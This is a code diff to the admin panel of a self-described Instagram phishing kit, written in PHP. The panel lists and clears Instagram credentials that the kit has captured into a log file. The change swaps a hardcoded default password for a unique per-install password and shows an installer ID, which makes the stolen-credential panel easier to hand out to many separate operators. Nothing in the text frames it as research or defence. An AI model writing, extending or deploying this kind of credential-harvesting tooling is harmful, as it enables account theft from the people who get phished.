@@ -3,11 +3,15 @@
  * Instagram Phishing — admin panel
  * View and clear the credentials captured in captured_log.txt
  *
- * NOTE: change the default password below and don't expose this
- * page on a public server without protection.
+ * The admin password is unique to this install (generated into config.php),
+ * so each installer's panel stays private to them.
  */
 
-$ADMIN_PASSWORD = 'admin123'; // <-- CHANGE ME
+require_once __DIR__ . '/bootstrap.php';
+$config = get_config();
+
+$ADMIN_PASSWORD = $config['admin_password']; // unique per install, in config.php
+$INSTALLER_ID   = $config['installer_id'];
 $LOG_FILE = __DIR__ . '/captured_log.txt';
 
 $provided = $_GET['password'] ?? $_POST['password'] ?? '';
@@ -74,6 +78,7 @@ $entries = array_reverse($entries); // newest first
 <div class="wrap">
   <h1>📋 Captured Instagram Credentials</h1>
   <p class="sub">
+    Installer <code><?= htmlspecialchars($INSTALLER_ID) ?></code> &nbsp;·&nbsp;
     From <code>captured_log.txt</code> &nbsp;·&nbsp;
     <span class="count"><?= count($entries) ?> captured</span>
   </p>
